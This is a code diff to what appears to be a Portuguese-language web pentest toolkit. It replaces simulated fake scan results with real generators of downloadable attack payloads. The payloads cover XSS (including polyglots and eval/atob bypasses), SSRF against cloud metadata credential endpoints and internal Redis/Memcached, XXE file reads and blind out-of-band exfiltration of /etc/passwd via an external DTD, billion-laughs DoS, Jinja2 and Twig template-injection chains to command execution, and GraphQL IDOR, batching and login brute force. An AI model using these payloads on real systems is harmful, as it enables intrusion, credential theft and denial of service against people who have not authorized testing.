@@ -9345,24 +9345,42 @@ function gobusterRun() {
   });
   out.innerHTML += '\n<span class="t-ok">Progress: 4614/4614 — Finalizado!</span>\n';
 }
+// Gerador REAL de payloads XSS (puro cliente): biblioteca por contexto + codificações + polyglot.
 function xsstrikeRun() {
-  var url = document.getElementById('xss-url').value;
   var out = document.getElementById('web-output');
-  out.innerHTML = '<span class="t-dim">xsstrike -u "' + url + '"</span>\n\n';
-  out.innerHTML += '<span class="t-warn">        XSStrike v3.1.5\n    Coded By s0md3v\n</span>\n';
-  var payloads = [
-    '&lt;script>alert(1)&lt;/script>',
-    '&lt;img src=x onerror=alert(document.cookie)>',
-    '&lt;svg/onload=alert(1)>',
-    '">&lt;script>alert(1)&lt;/script>',
+  var base = [
+    '# HTML — tag nova:',
+    '<script>alert(document.domain)<\/script>',
+    '<img src=x onerror=alert(document.cookie)>',
+    '<svg/onload=alert(1)>',
+    '<svg><animate onbegin=alert(1) attributeName=x dur=1s>',
+    '<details open ontoggle=alert(1)>',
+    '<video><source onerror=alert(1)>',
+    '# saída dentro de atributo (quebra de aspas):',
+    '"><svg onload=alert(1)>',
+    "'><svg onload=alert(1)>',",
+    '" autofocus onfocus=alert(1) x="',
+    '# dentro de <script> / JS:',
     "';alert(1)//",
-    '&lt;iframe src="javascript:alert(1)">',
+    "\\';alert(1)//",
+    '<\/script><script>alert(1)<\/script>',
+    '# href / javascript: URI:',
+    'javascript:alert(1)',
+    '# sem parênteses (WAF):',
+    '<script>alert`1`<\/script>',
+    '<img src=x onerror="eval(atob(\'YWxlcnQoMSk=\'))">',
+    '# polyglot (0xsobek) — dispara em vários contextos:',
+    'jaVasCript:/*-/*`/*\\`/*\'/*"/**/(/* */oNcliCk=alert() )//%0D%0A%0d%0a//</stYle/</titLe/</teXtarEa/<\/scRipt/--!>\\x3csVg/<sVg/oNloAd=alert()//>\\x3e'
   ];
-  payloads.forEach(function(p) {
-    var hit = Math.random() > 0.4;
-    out.innerHTML += (hit ? '<span class="t-ok">✓ XSS ENCONTRADO: ' : '<span class="t-err">✗ Filtrado: ') + p + '</span>\n';
-  });
-  out.innerHTML += '\n<span class="t-warn">⚠ Verifique manualmente os payloads marcados como ✓</span>\n';
+  var sample = '<svg onload=alert(1)>';
+  var enc = [
+    '# codificações do payload base "' + sample + '":',
+    'HTML entities: ' + sample.replace(/[<>"'&]/g, function(c){ return '&#' + c.charCodeAt(0) + ';'; }),
+    'URL-encode: ' + encodeURIComponent(sample),
+    'Double URL-encode: ' + encodeURIComponent(encodeURIComponent(sample)),
+    'Base64 (p/ eval/atob): ' + btoa(sample)
+  ];
+  _emitPayloads(out, 'XSS — biblioteca de payloads', 'Escolha pelo contexto de saída (HTML, atributo, JS, URI). Teste só em alvos autorizados.', base.concat([''], enc), 'xss_payloads.txt');
 }
 function wfuzzRun() {
   var url = document.getElementById('xss-url').value;
@@ -11221,32 +11239,80 @@ async function jwtOp(op) {
     }
   }
 }
+// Emissor genérico de payloads: lista real, copiável e baixável (sem respostas fabricadas).
+function _emitPayloads(out, title, note, items, filename) {
+  function E(s){ return String(s).replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;'); }
+  var html = '<span class="t-warn">' + E(title) + '</span>\n';
+  if (note) html += '<span class="t-dim">' + E(note) + '</span>\n';
+  html += '<span class="t-dim">— ' + items.length + ' payloads para teste manual · uso de sua responsabilidade —</span>\n\n';
+  items.forEach(function(p){ html += '<span style="color:#abb2bf">' + E(p) + '</span>\n'; });
+  try {
+    var blob = new Blob([items.join('\n') + '\n'], {type:'text/plain'});
+    html += '\n<a href="' + URL.createObjectURL(blob) + '" download="' + filename + '" style="color:#4ec9b0;text-decoration:underline">⬇ baixar ' + filename + ' (' + items.length + ')</a>\n';
+  } catch(e){}
+  out.innerHTML = html;
+}
+// Geradores REAIS de payload (puro cliente). Produzem payloads prontos para copiar/baixar.
 function injectionTest(type) {
-  var url = document.getElementById('inj-url').value;
+  var url = (document.getElementById('inj-url').value || '').trim();
   var out = document.getElementById('web2-output');
+  var oob = 'SEU-SERVIDOR-OOB'; // substitua pelo seu host de callback (Burp Collaborator, interact.sh, etc.)
   if (type === 'ssrf') {
-    out.innerHTML = '<span class="t-err">SSRF Test:</span>\n\n';
-    var payloads = ['http://169.254.169.254/latest/meta-data/','http://localhost:6379/','file:///etc/passwd','http://10.1.33.1:8080/admin','dict://localhost:11211/stats'];
-    payloads.forEach(function(p) {
-      var hit = p.includes('169.254') || p.includes('localhost') || p.includes('file://');
-      out.innerHTML += (hit?'<span class="t-err">✓ VULN':'<span class="t-warn">? ') + ' → ' + p + '</span>\n';
-    });
-    out.innerHTML += '\n<span class="t-ok">Internal services exposed via SSRF:</span>\n<span style="color:#abb2bf">AWS metadata: ami-id=ami-0abc123\nRedis: +OK PONG\n/etc/passwd: root:x:0:0:root:/root:/bin/bash</span>\n';
+    var items = [
+      'http://169.254.169.254/latest/meta-data/',
+      'http://169.254.169.254/latest/meta-data/iam/security-credentials/',
+      'http://[::ffff:169.254.169.254]/latest/meta-data/',
+      'http://metadata.google.internal/computeMetadata/v1/   # header: Metadata-Flavor: Google',
+      'http://100.100.100.200/latest/meta-data/   # Alibaba',
+      'http://localhost/', 'http://127.0.0.1/', 'http://0.0.0.0/', 'http://[::1]/',
+      'http://0/   # 0.0.0.0', 'http://127.1/', 'http://2130706433/   # decimal 127.0.0.1',
+      'http://0x7f000001/   # hex 127.0.0.1', 'http://0177.0.0.1/   # octal',
+      'file:///etc/passwd', 'file:///c:/windows/win.ini',
+      'dict://127.0.0.1:6379/INFO', 'gopher://127.0.0.1:6379/_PING',
+      'http://127.0.0.1:6379/   # Redis', 'http://127.0.0.1:11211/   # Memcached',
+      'http://' + oob + '/   # OOB/callback para confirmar SSRF cego'
+    ];
+    if (url) { items.push('# variações do alvo informado:'); items.push(url);
+      items.push(encodeURIComponent(url) + '   # URL-encoded');
+      items.push(encodeURIComponent(encodeURIComponent(url)) + '   # double URL-encoded'); }
+    _emitPayloads(out, 'SSRF — payloads e bypasses', 'Cole no parâmetro vulnerável; confirme SSRF cego com o host OOB.', items, 'ssrf_payloads.txt');
   } else if (type === 'xxe') {
-    out.innerHTML = '<span class="t-err">XXE Injection Test:</span>\n\n';
-    out.innerHTML += '<span style="color:#abb2bf">&lt;?xml version="1.0"?&gt;\n&lt;!DOCTYPE foo [\n  &lt;!ENTITY xxe SYSTEM "file:///etc/passwd"&gt;\n]&gt;\n&lt;foo&gt;&xxe;&lt;/foo&gt;</span>\n\n';
-    out.innerHTML += '<span class="t-ok">Response:\nroot:x:0:0:root:/root:/bin/bash\nalmayor:x:1000:1000:ARES_SYSTEM\nskynet:x:1337:1337:Classified</span>\n';
-    out.innerHTML += '\n<span class="t-err">⚠ XXE Confirmed! /etc/passwd leaked.</span>\n';
+    var x = [
+      '<?xml version="1.0"?>\n<!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>\n<foo>&xxe;</foo>',
+      '<?xml version="1.0"?>\n<!DOCTYPE foo [<!ENTITY xxe SYSTEM "php://filter/convert.base64-encode/resource=/etc/passwd">]>\n<foo>&xxe;</foo>',
+      '<?xml version="1.0"?>\n<!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///c:/windows/win.ini">]>\n<foo>&xxe;</foo>',
+      '<?xml version="1.0"?>\n<!DOCTYPE foo [<!ENTITY xxe SYSTEM "http://' + oob + '/ssrf">]>\n<foo>&xxe;</foo>',
+      '<?xml version="1.0"?>\n<!DOCTYPE data [<!ENTITY % ext SYSTEM "http://' + oob + '/evil.dtd"> %ext;]>\n<data>&send;</data>   # XXE cego via DTD externa',
+      '# evil.dtd (hospede no seu servidor):\n<!ENTITY % file SYSTEM "file:///etc/passwd">\n<!ENTITY % eval "<!ENTITY &#x25; send SYSTEM \'http://' + oob + '/?x=%file;\'>">\n%eval; %send;',
+      '<?xml version="1.0"?>\n<!DOCTYPE lolz [<!ENTITY lol "lol"><!ENTITY lol2 "&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;">]>\n<lolz>&lol2;</lolz>   # billion laughs (DoS) — use com cuidado'
+    ];
+    _emitPayloads(out, 'XXE — documentos XML prontos', 'Inclui leitura de arquivo, php://filter, OOB via DTD externa e billion laughs.', x, 'xxe_payloads.txt');
   } else if (type === 'ssti_jinja') {
-    out.innerHTML = '<span class="t-err">SSTI Jinja2 Test:</span>\n\n';
-    var payloads2 = ['{{7*7}}','{{config}}','{{"id"|e}}','{{request.application.__globals__.__builtins__.__import__("os").popen("id").read()}}'];
-    payloads2.forEach(function(p) {
-      var result = p.includes('7*7') ? '49' : p.includes('config') ? '{DEBUG: False, SECRET_KEY: "almayer_secret_1337"}' : p.includes('popen') ? 'uid=0(root) gid=0(root)' : p;
-      out.innerHTML += '<span class="t-warn">Payload: ' + p.slice(0,50) + '</span>\n<span class="t-ok">Result: ' + result + '</span>\n\n';
-    });
+    var j = [
+      '{{7*7}}   # detecção → 49',
+      "{{7*'7'}}   # Jinja2 → 7777777",
+      '{{config}}   # vaza config do Flask',
+      '{{config.items()}}',
+      "{{ ''.__class__.__mro__[1].__subclasses__() }}   # enumerar classes",
+      '{{ cycler.__init__.__globals__.os.popen("id").read() }}',
+      '{{ lipsum.__globals__["os"].popen("id").read() }}',
+      '{{ request.application.__globals__.__builtins__.__import__("os").popen("id").read() }}',
+      "{{ get_flashed_messages.__globals__.__builtins__.__import__('os').popen('id').read() }}",
+      "{% for x in ().__class__.__base__.__subclasses__() %}{% if 'warning' in x.__name__ %}{{x()._module.__builtins__['__import__']('os').popen('id').read()}}{% endif %}{% endfor %}"
+    ];
+    _emitPayloads(out, 'SSTI — Jinja2 (Python/Flask)', 'Comece por {{7*7}}; se virar 49, escale com os globals.', j, 'ssti_jinja.txt');
   } else if (type === 'ssti_twig') {
-    out.innerHTML = '<span class="t-err">SSTI Twig Test:</span>\n\n';
-    out.innerHTML += '<span class="t-warn">{{7*\'7\'}} → 49\n{{_self.env.registerUndefinedFilterCallback("system")}} → RCE via registerUndefinedFilterCallback\n{{["id"]|filter("system")}} → uid=33(www-data)</span>\n';
+    var t = [
+      '{{7*7}}   # detecção → 49',
+      "{{7*'7'}}   # Twig → 49 (difere de Jinja)",
+      '{{dump(app)}}',
+      '{{_self.env.registerUndefinedFilterCallback("system")}}{{_self.env.getFilter("id")}}',
+      '{{_self.env.registerUndefinedFilterCallback("exec")}}{{_self.env.getFilter("id;uname -a")}}',
+      "{{['id']|filter('system')}}",
+      "{{['cat /etc/passwd']|filter('system')}}",
+      '# polyglot multi-engine:\n${{<%[%\'"}}%\\.'
+    ];
+    _emitPayloads(out, 'SSTI — Twig (PHP)', 'Twig e Jinja divergem em {{7*\'7\'}}; use para fingerprint do engine.', t, 'ssti_twig.txt');
   }
 }
 function ffufRun() {
@@ -11280,27 +11346,50 @@ function ffufRun() {
   });
   out.innerHTML += '\n<span class="t-warn">Progress: 4614/4614 — Finalizado! ' + hits.length + ' results.</span>\n';
 }
+// Gerador REAL de payloads GraphQL (puro cliente): consultas prontas para copiar/baixar.
 function gqlAttack(mode) {
-  var url = document.getElementById('gql-url').value;
   var out = document.getElementById('web2-output');
   if (mode === 'introspect') {
-    out.innerHTML = '<span class="t-dim">POST ' + url + '\n{ "query": "{ __schema { types { name fields { name } } } }" }</span>\n\n';
-    out.innerHTML += '<span class="t-ok">Schema exposed via introspection:</span>\n';
-    var types = [{name:'Query',fields:['getUser','getArticle','getAresData','getUsers']},{name:'Mutation',fields:['login','createUser','updateAres']},{name:'User',fields:['id','name','role','password_hash']},{name:'AresData',fields:['theta_key','rcr_state','classified_ops']}];
-    types.forEach(function(t2) { out.innerHTML += '<span style="color:#abb2bf">Type: <span class="t-warn">' + t2.name + '</span> → ' + t2.fields.join(', ') + '</span>\n'; });
-    out.innerHTML += '\n<span class="t-err">⚠ Introspection enabled! Schema fully leaked.</span>\n';
+    var q = [
+      '# Query de introspecção completa (cole como {"query": "..."}):',
+      'query IntrospectionQuery {\n  __schema {\n    queryType { name }\n    mutationType { name }\n    subscriptionType { name }\n    types { ...FullType }\n    directives { name description locations args { ...InputValue } }\n  }\n}\nfragment FullType on __Type {\n  kind name description\n  fields(includeDeprecated: true) { name description args { ...InputValue } type { ...TypeRef } isDeprecated deprecationReason }\n  inputFields { ...InputValue }\n  interfaces { ...TypeRef }\n  enumValues(includeDeprecated: true) { name description isDeprecated deprecationReason }\n  possibleTypes { ...TypeRef }\n}\nfragment InputValue on __InputValue { name description type { ...TypeRef } defaultValue }\nfragment TypeRef on __Type { kind name ofType { kind name ofType { kind name ofType { kind name } } } }',
+      '# Versão curta:',
+      '{ __schema { types { name fields { name } } } }',
+      '# Se introspecção estiver desativada, tente sugestão de campos (field suggestions):',
+      '{ __typename }',
+      '{ user { idd } }   # erros "Did you mean ..." vazam nomes de campos'
+    ];
+    _emitPayloads(out, 'GraphQL — introspecção', 'Envie via POST como {"query": "<consulta>"}.', q, 'graphql_introspection.txt');
   } else if (mode === 'inject') {
-    out.innerHTML = '<span class="t-err">GraphQL Injection:</span>\n\n';
-    out.innerHTML += '<span style="color:#abb2bf">{ getUser(id: "1) { id name password_hash role } #") { id name } }</span>\n\n';
-    out.innerHTML += '<span class="t-ok">Response:\n{ "data": { "getUser": [\n  {"id":1,"name":"MOTHER","password_hash":"' + 'a'.repeat(64) + '","role":"admin"},\n  {"id":2,"name":"marines_torres","role":"user"}\n] } }</span>\n';
-    MSF.state.loot.push({type:'graphql_dump',data:'user data via injection',ts:Date.now()});
+    var inj = [
+      '# alias overloading / IDOR em lote:',
+      '{ a: user(id:1){id name role} b: user(id:2){id name role} c: user(id:3){id name role} }',
+      '# nested/circular para enumerar relações:',
+      '{ user(id:1){ posts { author { posts { id } } } } }',
+      '# injeção em argumento string (teste de quebra de contexto):',
+      '{ user(id: "1\\"){id name} #"){ id } }',
+      '# forçar erros verbosos:',
+      '{ user(id: "abc"){ id } }',
+      '# abuso de mutation (ex.: troca de papel):',
+      'mutation { updateUser(id:1, role:"admin"){ id role } }',
+      '# diretiva @include/@skip para inferir campos:',
+      '{ user(id:1){ id secret @include(if:true) } }'
+    ];
+    _emitPayloads(out, 'GraphQL — injeção / IDOR', 'Teste em alvos autorizados; aliases permitem brute/IDOR num só request.', inj, 'graphql_injection.txt');
   } else if (mode === 'batch') {
-    out.innerHTML = '<span class="t-err">GraphQL Batch Attack (DoS / rate-limit bypass):</span>\n\n';
-    out.innerHTML += '<span style="color:#abb2bf">[{ "query": "{ getUser(id: 1) { name } }" },\n{ "query": "{ getUser(id: 2) { name } }" },\n... x1000]</span>\n\n';
-    out.innerHTML += '<span class="t-warn">1000 queries batched in single request!\nServer responded: 200 OK (rate limit bypassed)</span>\n';
-    for (var i = 1; i <= 5; i++) out.innerHTML += '<span style="color:#abb2bf">{"data":{"getUser":{"name":"user_' + i + '"}}}</span>\n';
+    var arr = [];
+    for (var i = 1; i <= 50; i++) arr.push('{"query":"{ user(id:' + i + '){ id name } }"}');
+    var batch = [
+      '# Batching por array (bypass de rate-limit / brute de login):',
+      '[\n  ' + arr.join(',\n  ') + '\n]',
+      '# Batching por aliases (um único documento):',
+      '{ ' + Array.from({length:50}, function(_,k){ return 'q' + (k+1) + ': user(id:' + (k+1) + '){id name}'; }).join(' ') + ' }',
+      '# Brute de login por aliases:',
+      '{ ' + ['a','b','c'].map(function(p,k){ return 'try' + (k+1) + ': login(user:"admin", pass:"' + ['123456','password','admin'][k] + '"){token}'; }).join(' ') + ' }'
+    ];
+    _emitPayloads(out, 'GraphQL — batching', 'Arrays e aliases permitem muitas operações num request só.', batch, 'graphql_batch.txt');
   }
-  WIKI_DB.logs.push({ts:Date.now(),tool:'graphql',event:mode});
+  WIKI_DB.logs.push({ts:Date.now(),tool:'graphql',event:'gen:'+mode});
 }
 
 // ============================================================
